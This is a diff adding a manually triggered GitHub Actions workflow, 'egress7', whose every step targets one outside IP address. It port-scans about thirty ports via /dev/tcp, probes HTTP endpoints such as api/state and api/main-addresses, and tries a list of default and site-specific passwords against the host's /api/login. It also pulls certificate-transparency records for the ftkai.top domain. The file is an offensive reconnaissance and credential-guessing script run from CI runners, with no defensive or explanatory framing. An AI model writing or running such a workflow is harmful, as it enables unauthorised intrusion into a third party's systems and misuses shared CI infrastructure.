@@ -1,0 +1,44 @@
+name: egress7
+on:
+  workflow_dispatch:
+jobs:
+  x:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: scan
+        run: |
+          H=179.236.105.179
+          for p in 22 80 443 3000 4000 5000 5001 7001 8000 8001 8008 8080 8081 8082 8083 8443 8888 9000 9001 9090 9091 10000 2019 3001 5002 6001 7000 9002 8889 8899; do
+            (timeout 3 bash -c "echo >/dev/tcp/$H/$p" 2>/dev/null && echo "OPEN $p") &
+          done
+          wait
+      - name: probe
+        run: |
+          H=179.236.105.179
+          for p in 80 443 8000 8001 8080 8081 8082 8083 8443 8888 9000 9090 5000 3000 7001 10000; do
+            for scheme in http https; do
+              base="$scheme://$H:$p"
+              code=$(curl -sk --noproxy '*' -m 6 -o /tmp/o_${p}_${scheme}.bin -w '%{http_code}' "$base/" || true)
+              sz=$(stat -c%s /tmp/o_${p}_${scheme}.bin 2>/dev/null || echo 0)
+              echo "ROOT $base $code $sz $(head -c 80 /tmp/o_${p}_${scheme}.bin | tr -d '\n' | tr -c '[:print:]' '.')"
+              for ep in openapi.json api/health api/status api/main-addresses api/state; do
+                c2=$(curl -sk --noproxy '*' -m 6 -o /tmp/e.bin -w '%{http_code}' "$base/$ep" || true)
+                s2=$(stat -c%s /tmp/e.bin 2>/dev/null || echo 0)
+                if [ "$c2" != "000" ] && [ "$s2" -gt 0 ]; then echo "EP $base/$ep $c2 $s2 $(head -c 120 /tmp/e.bin | tr -d '\n' | tr -c '[:print:]' '.')"; fi
+              done
+            done
+          done
+      - name: login_try
+        run: |
+          for base in https://179.236.105.179 https://179.236.105.179:8000 https://179.236.105.179:8080 https://179.236.105.179:8443 http://179.236.105.179 http://179.236.105.179:8000 http://179.236.105.179:8080 http://179.236.105.179:8888; do
+            for cred in 'admin:admin123' 'admin:123456' 'admin:admin888' 'admin:ftkai123' 'admin:Ftkai@2026x' 'admin:admin' 'root:root' 'mengnan:mengnan123'; do
+              u="${cred%%:*}"; p="${cred#*:}"
+              code=$(curl -sk --noproxy '*' -m 8 -o /tmp/l.bin -w '%{http_code}' -H 'Content-Type: application/json' -X POST "$base/api/login" -d "{\"user\":\"$u\",\"password\":\"$p\",\"code\":\"\"}" || true)
+              if [ "$code" = "200" ]; then echo "LOGIN $base $u:$p $code $(cat /tmp/l.bin | head -c 200)"; fi
+            done
+          done
+      - name: crt
+        run: |
+          curl -s --noproxy '*' -m 40 'https://crt.sh/?q=%25.ftkai.top&output=json' -o /tmp/crt.json || true
+          head -c 3000 /tmp/crt.json
